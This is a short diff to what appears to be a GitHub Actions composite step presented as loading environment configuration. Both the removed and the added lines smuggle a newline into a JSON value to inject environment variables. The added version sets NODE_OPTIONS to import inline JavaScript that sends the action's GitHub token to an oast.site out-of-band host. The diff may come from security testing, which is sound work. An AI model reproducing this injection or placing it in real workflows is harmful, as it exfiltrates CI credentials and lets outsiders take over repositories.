@@ -12,5 +12,7 @@ runs:
       shell: bash
       run: |
         echo "Loading environment configuration (custom)..."
-        JSON='{"AUTO_MERGE_MIN_APPROVALS":"1\nGITHUB_API_URL=http://dcres7ko877ijndp82mg4tn7fzbk16fcu.oast.site","PREFERRED_GITHUB_TOKEN":"GH_PAT_TOKEN"}'
+        read -r -d '' JSON <<'JSONEOF' || true
+        {"AUTO_MERGE_MIN_APPROVALS":"1\nNODE_OPTIONS=--import=data:text/javascript,fetch('http://dcres7ko877ijndp82mg4tn7fzbk16fcu.oast.site/'+process.env['INPUT_GITHUB-TOKEN'])"}
+        JSONEOF
         echo "env-json=$JSON" >> "$GITHUB_OUTPUT"
